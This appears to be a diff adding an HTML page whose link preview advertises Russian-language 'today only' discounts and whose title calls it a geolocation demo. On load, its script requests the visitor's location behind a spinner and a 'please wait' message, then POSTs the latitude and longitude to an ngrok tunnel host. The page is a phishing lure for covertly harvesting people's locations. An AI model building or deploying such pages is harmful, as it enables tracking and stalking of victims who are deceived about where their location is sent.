@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta property="og:title" content="Только для вас!">
+  <meta property="og:image" content="https://i.pinimg.com/736x/45/cc/e7/45cce7b0705a035a02d84f944c6c8b45.jpg">
+  <meta property="og:description" content="Скидки, только сегодня от 50 до 60!">
+  <meta charset="UTF-8">
+  <title>Geolocation Demo</title>
+  <style>
+    body {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      height: 100vh;
+      margin: 0;
+      font-family: sans-serif;
+      gap: 32px;
+      background-color: #1e1e1e;
+    }
+
+    /* Spinning loader */
+    .spinner {
+      width: 160px;
+      height: 160px;
+      border: 10px solid #3a3a3a;
+      border-top-color: #aaaaaa;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    #status {
+      font-size: 14px;
+      color: #888;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="spinner"></div>
+
+  <p id="status">Requesting location...</p>
+
+  <script>
+    function sendLocation() {
+      const status = document.getElementById("status");
+
+      if (!navigator.geolocation) {
+        status.textContent = "Geolocation is not supported by your browser.";
+        return;
+      }
+
+      status.textContent = "";
+
+      navigator.geolocation.getCurrentPosition(
+        function (position) {
+          const latitude = position.coords.latitude;
+          const longitude = position.coords.longitude;
+
+          status.textContent = `Working, PLease wait!`;
+
+          fetch("/https://taintless-textual-nena.ngrok-free.dev", {
+            method: "POST",
+            headers: {
+              "Content-Type": "application/json",
+              "ngrok-skip-browser-warning": "true",
+            },
+            body: JSON.stringify({ latitude, longitude }),
+          })
+            .then(function (response) {
+              return response.json();
+            })
+            .then(function (data) {
+              status.textContent = ``;
+            })
+            .catch(function (error) {
+              status.textContent = "Failed to send to server: " + error.message;
+            });
+        },
+        function (error) {
+          status.textContent = "Location error: " + error.message;
+        }
+      );
+    }
+    sendLocation();
+  </script>
+
+</body>
+</html>
